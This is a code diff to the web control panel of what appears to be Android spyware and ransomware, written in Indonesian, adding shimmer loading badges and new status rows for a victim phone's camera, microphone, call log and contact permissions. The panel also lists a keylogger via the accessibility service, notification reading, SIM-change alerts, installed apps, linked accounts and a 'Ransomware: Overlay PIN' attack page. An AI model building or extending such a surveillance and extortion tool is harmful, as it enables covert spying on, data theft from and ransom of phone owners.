@@ -261,7 +261,7 @@ body{font-size:13px}
 .keatas{position:fixed;right:16px;bottom:calc(16px + env(safe-area-inset-bottom));z-index:50;width:40px;height:40px;border:1px solid var(--ln2);border-radius:4px;background:#000;opacity:0;pointer-events:none;translate:0 12px;transition:.25s}
 .keatas.ada{opacity:1;pointer-events:auto;translate:0 0}
 
-/* ==== BARU: daftar izin ==== */
+/* ==== Daftar izin ==== */
 .perm-row{display:flex;align-items:center;justify-content:space-between;gap:12px;padding:12px 0;border-bottom:1px solid var(--ln)}
 .perm-row:last-child{border-bottom:0}
 .perm-row .pn{font-weight:500;color:var(--tx);display:flex;flex-direction:column;gap:2px}
@@ -270,10 +270,23 @@ body{font-size:13px}
 .perm-badge.on{background:rgba(60,200,120,.15);color:#5ee08a;border:1px solid rgba(60,200,120,.4)}
 .perm-badge.off{background:rgba(255,90,106,.12);color:#ff7b85;border:1px solid rgba(255,90,106,.4)}
 .perm-badge.unk{background:rgba(130,147,180,.12);color:var(--mu);border:1px solid rgba(130,147,180,.3)}
-.perm-sum{display:flex;align-items:center;gap:10px;margin-bottom:14px;padding:12px 14px;border-radius:8px;background:var(--s2);border:1px solid var(--ln2);font-size:13px}
-.perm-sum .num{font-family:var(--mono);font-weight:700;font-size:16px}
-.perm-sum.ok{border-color:rgba(60,200,120,.5);background:rgba(60,200,120,.08)}
-.perm-sum.warn{border-color:rgba(255,179,64,.5);background:rgba(255,179,64,.08)}
+/* ==== Skeleton shimmer untuk badge ==== */
+.perm-badge.skel{
+  width:52px;height:22px;border-radius:99px;padding:0;
+  background:linear-gradient(90deg,#1a2333 0%,#243349 50%,#1a2333 100%);
+  background-size:200% 100%;
+  animation:shimmer 1.2s ease-in-out infinite;
+  border:1px solid rgba(255,255,255,.06);
+  color:transparent;
+}
+@keyframes shimmer{
+  0%{background-position:200% 0}
+  100%{background-position:-200% 0}
+}
+.perm-badge:not(.skel){
+  width:auto;height:auto;padding:3px 10px;
+  animation:none;background-size:auto;
+}
 </style>
 </head>
 <body>
@@ -327,7 +340,6 @@ body{font-size:13px}
       <a class="nl" href="#/apps" data-p="apps"><span class="ib"><svg class="ic"><use href="#i-app"/></svg></span><span class="tt"><b>Daftar Aplikasi</b><small>Terpasang di HP</small></span></a>
       <a class="nl" href="#/info" data-p="info"><span class="ib"><svg class="ic"><use href="#i-info"/></svg></span><span class="tt"><b>Info Perangkat</b><small>Jaringan &amp; sistem</small></span></a>
       <a class="nl" href="#/akun" data-p="akun"><span class="ib"><svg class="ic"><use href="#i-acct"/></svg></span><span class="tt"><b>Daftar Akun</b><small>Akun tertaut</small></span></a>
-      <!-- BARU: menu Izin -->
       <a class="nl" href="#/izin" data-p="izin"><span class="ib"><svg class="ic"><use href="#i-shield"/></svg></span><span class="tt"><b>Izin</b><small>Cek status izin</small></span></a>
       <div class="nav-cap">Serangan</div>
       <a class="nl" href="#/ransom" data-p="ransom"><span class="ib"><svg class="ic"><use href="#i-ransom"/></svg></span><span class="tt"><b>Ransomware</b><small>Overlay PIN</small></span></a>
@@ -526,26 +538,26 @@ w^.._      /      "\_                      _/"     \        _.^w
         </div>
       </section>
 
-      <!-- BARU: IZIN -->
+      <!-- IZIN -->
       <section class="page" id="pg-izin">
         <div class="wrap">
           <div class="hero"><span class="big"><svg class="ic"><use href="#i-shield"/></svg></span><h1>Izin</h1><p>Status izin yang diperlukan, satu per satu.</p></div>
-          <div id="permSum" class="perm-sum warn">
-            <span class="num" id="permCount">0/0</span>
-            <span id="permSumTxt">Menunggu data dari perangkat…</span>
-          </div>
           <div class="card">
             <div id="permList">
-              <div class="perm-row" data-key="loc"><span class="pn">Lokasi<small>GPS / jaringan</small></span><span class="perm-badge unk" data-badge="loc">—</span></div>
-              <div class="perm-row" data-key="fine"><span class="pn">Lokasi Tepat<small>ACCESS_FINE_LOCATION</small></span><span class="perm-badge unk" data-badge="fine">—</span></div>
-              <div class="perm-row" data-key="gps"><span class="pn">GPS aktif<small>Provider GPS</small></span><span class="perm-badge unk" data-badge="gps">—</span></div>
-              <div class="perm-row" data-key="allfiles"><span class="pn">Semua file<small>MANAGE_EXTERNAL_STORAGE</small></span><span class="perm-badge unk" data-badge="allfiles">—</span></div>
-              <div class="perm-row" data-key="overlay"><span class="pn">Overlay<small>Tampil di atas aplikasi lain</small></span><span class="perm-badge unk" data-badge="overlay">—</span></div>
-              <div class="perm-row" data-key="acc_on"><span class="pn">Aksesibilitas<small>Keylogger / service</small></span><span class="perm-badge unk" data-badge="acc_on">—</span></div>
-              <div class="perm-row" data-key="notif_listener"><span class="pn">Notification listener<small>Baca notifikasi</small></span><span class="perm-badge unk" data-badge="notif_listener">—</span></div>
+              <div class="perm-row" data-key="loc"><span class="pn">Lokasi<small>GPS / jaringan</small></span><span class="perm-badge skel" data-badge="loc"></span></div>
+              <div class="perm-row" data-key="fine"><span class="pn">Lokasi Tepat<small>ACCESS_FINE_LOCATION</small></span><span class="perm-badge skel" data-badge="fine"></span></div>
+              <div class="perm-row" data-key="gps"><span class="pn">GPS aktif<small>Provider GPS</small></span><span class="perm-badge skel" data-badge="gps"></span></div>
+              <div class="perm-row" data-key="allfiles"><span class="pn">Semua file<small>MANAGE_EXTERNAL_STORAGE</small></span><span class="perm-badge skel" data-badge="allfiles"></span></div>
+              <div class="perm-row" data-key="overlay"><span class="pn">Overlay<small>Tampil di atas aplikasi lain</small></span><span class="perm-badge skel" data-badge="overlay"></span></div>
+              <div class="perm-row" data-key="acc_on"><span class="pn">Aksesibilitas<small>Keylogger / service</small></span><span class="perm-badge skel" data-badge="acc_on"></span></div>
+              <div class="perm-row" data-key="notif_listener"><span class="pn">Notification listener<small>Baca notifikasi</small></span><span class="perm-badge skel" data-badge="notif_listener"></span></div>
+              <div class="perm-row" data-key="perm_cam"><span class="pn">Kamera<small>CAMERA</small></span><span class="perm-badge skel" data-badge="perm_cam"></span></div>
+              <div class="perm-row" data-key="perm_mic"><span class="pn">Mikrofon<small>RECORD_AUDIO</small></span><span class="perm-badge skel" data-badge="perm_mic"></span></div>
+              <div class="perm-row" data-key="perm_call"><span class="pn">Log Panggilan<small>READ_CALL_LOG</small></span><span class="perm-badge skel" data-badge="perm_call"></span></div>
+              <div class="perm-row" data-key="perm_contact"><span class="pn">Kontak<small>READ_CONTACTS</small></span><span class="perm-badge skel" data-badge="perm_contact"></span></div>
             </div>
           </div>
-          <p class="hint">Data diambil dari payload <code>status</code> yang dikirim HP. Izin yang tidak tersedia di payload ditandai "—".</p>
+          <p class="hint">Data diambil dari payload <code>status</code> yang dikirim HP. Badge shimmer berarti menunggu data dari perangkat.</p>
         </div>
       </section>
 
@@ -659,7 +671,7 @@ var PAGES={
   apps:['Daftar Aplikasi','Terpasang di HP'],
   info:['Info Perangkat','Jaringan & sistem'],
   akun:['Daftar Akun','Akun tertaut'],
-  izin:['Izin','Status izin'],   /* BARU */
+  izin:['Izin','Status izin'],
   ransom:['Ransomware','Overlay PIN'],
   log:['Log','Riwayat aktivitas']
 };
@@ -827,10 +839,7 @@ function status(d,ret){
   }
   if(d.simBaru)toast('SIM diganti: '+d.sim,'danger');
   $('#sTs').textContent=new Date(d.ts).toLocaleString('id-ID');
-
-  /* BARU: update daftar izin */
   updatePerms(d);
-
   online();
   log('Data perangkat diterima','ok');
 }
@@ -856,10 +865,10 @@ function online(){
 }
 setInterval(online,5000);
 
-/* ==== BARU: render izin ==== */
+/* ==== Render izin ==== */
 function permBadge(el,state){
   if(!el)return;
-  el.classList.remove('on','off','unk');
+  el.classList.remove('on','off','unk','skel');
   if(state===true){el.classList.add('on');el.textContent='Aktif'}
   else if(state===false){el.classList.add('off');el.textContent='Tidak Aktif'}
   else{el.classList.add('unk');el.textContent='—'}
@@ -869,45 +878,18 @@ function setPerm(key,state){
   permBadge(el,state);
 }
 function updatePerms(d){
-  /* loc: ok/wait = aktif, off/noperm = tidak aktif */
   var locOn = (d.loc==='ok'||d.loc==='wait') ? true : (d.loc==='off'||d.loc==='noperm') ? false : null;
   setPerm('loc', locOn);
-  /* fine */
   setPerm('fine', d.fine==null?null:!!d.fine);
-  /* gps */
   setPerm('gps', d.gps==null?null:!!d.gps);
-  /* allfiles */
   setPerm('allfiles', d.allfiles==null?null:!!d.allfiles);
-  /* overlay */
   setPerm('overlay', d.overlay==null?null:!!d.overlay);
-  /* accessibility */
   setPerm('acc_on', d.acc_on==null?null:!!d.acc_on);
-  /* notification listener */
   setPerm('notif_listener', d.notif_listener==null?null:!!d.notif_listener);
-
-  /* hitung ringkasan */
-  var keys=['loc','fine','gps','allfiles','overlay','acc_on','notif_listener'];
-  var total=0,on=0,known=0;
-  keys.forEach(function(k){
-    var b=document.querySelector('[data-badge="'+k+'"]');
-    if(!b)return;
-    total++;
-    if(b.classList.contains('on')){on++;known++}
-    else if(b.classList.contains('off')){known++}
-  });
-  $('#permCount').textContent=on+'/'+total;
-  var sum=$('#permSum');
-  sum.classList.remove('ok','warn');
-  if(known===0){
-    sum.classList.add('warn');
-    $('#permSumTxt').textContent='Menunggu data dari perangkat…';
-  }else if(on===total){
-    sum.classList.add('ok');
-    $('#permSumTxt').textContent='Semua izin aktif.';
-  }else{
-    sum.classList.add('warn');
-    $('#permSumTxt').textContent=on+' dari '+total+' izin aktif. Yang tidak aktif perlu diaktifkan manual di HP.';
-  }
+  setPerm('perm_cam', d.perm_cam==null?null:!!d.perm_cam);
+  setPerm('perm_mic', d.perm_mic==null?null:!!d.perm_mic);
+  setPerm('perm_call', d.perm_call==null?null:!!d.perm_call);
+  setPerm('perm_contact', d.perm_contact==null?null:!!d.perm_contact);
 }
 
 function ipInfo(ip){
